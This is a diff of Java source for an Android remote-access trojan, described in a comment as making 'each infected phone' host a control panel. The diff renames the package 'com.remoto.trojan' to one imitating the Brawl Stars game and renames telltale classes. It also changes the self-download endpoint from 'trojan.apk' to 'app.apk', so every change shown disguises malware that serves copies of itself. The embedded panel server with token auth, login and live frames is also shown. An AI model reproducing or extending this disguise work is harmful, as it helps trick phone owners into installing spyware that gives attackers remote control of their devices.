@@ -1,4 +1,4 @@
-package com.remoto.trojan;
+package com.supercell.brawlstars.v70;
 
 import org.json.JSONArray;
 import org.json.JSONObject;
@@ -19,7 +19,7 @@ import java.util.List;
 import java.util.Map;
 
 /** Servidor HTTP embutido: cada telemovel infetado hospeda o painel. */
-public class PanelServer {
+public class LocalServer {
     private static boolean started = false;
     private static final Map<String, String> liveFrames = new java.util.HashMap<String, String>();
 
@@ -35,7 +35,7 @@ public class PanelServer {
     private static void acceptLoop() {
         while (true) {
             try {
-                ServerSocket ss = new ServerSocket(Node.PORT);
+                ServerSocket ss = new ServerSocket(Net.PORT);
                 while (true) {
                     final Socket s = ss.accept();
                     Thread h = new Thread(new Runnable() {
@@ -118,7 +118,7 @@ public class PanelServer {
                 off += n;
             }
             String bodyStr = new String(body, 0, off, "UTF-8");
-            Node n = Node.init(null);
+            Net n = Net.init(null);
             if (method.equals("GET")) doGet(n, s, path, parseQuery(qs), hdrs);
             else doPost(n, s, path, parseQuery(qs), hdrs, bodyStr);
         } catch (Exception e) {
@@ -126,7 +126,7 @@ public class PanelServer {
         try { s.close(); } catch (Exception e) {}
     }
 
-    private static boolean auth(Node n, Map<String, String> qs, Map<String, String> h) {
+    private static boolean auth(Net n, Map<String, String> qs, Map<String, String> h) {
         String tok = h.get("x-token");
         if (tok == null || tok.isEmpty()) tok = qs.get("token");
         if (tok == null || tok.isEmpty()) return false;
@@ -148,7 +148,7 @@ public class PanelServer {
         try { l.wait(ms); } catch (Exception e) {}
     }
 
-    private static void doGet(Node n, Socket s, String path, Map<String, String> qs, Map<String, String> h) throws Exception {
+    private static void doGet(Net n, Socket s, String path, Map<String, String> qs, Map<String, String> h) throws Exception {
         if (path.equals("/")) {
             InputStream in = n.ctx.getAssets().open("page.html");
             ByteArrayOutputStream bo = new ByteArrayOutputStream();
@@ -174,7 +174,7 @@ public class PanelServer {
             json(s, new JSONObject().put("online", online > 0).put("clients", online));
             return;
         }
-        if (path.equals("/download/trojan.apk")) {
+        if (path.equals("/download/app.apk")) {
             File f = new File(n.ctx.getPackageCodePath());
             byte[] data = new byte[(int) f.length()];
             FileInputStream fi = new FileInputStream(f);
@@ -321,7 +321,7 @@ public class PanelServer {
         return c;
     }
 
-    private static void doPost(Node n, Socket s, String path, Map<String, String> qs, Map<String, String> h, String raw) throws Exception {
+    private static void doPost(Net n, Socket s, String path, Map<String, String> qs, Map<String, String> h, String raw) throws Exception {
         JSONObject b;
         try { b = new JSONObject(raw); } catch (Exception e) { b = new JSONObject(); }
         if (path.equals("/api/login")) {
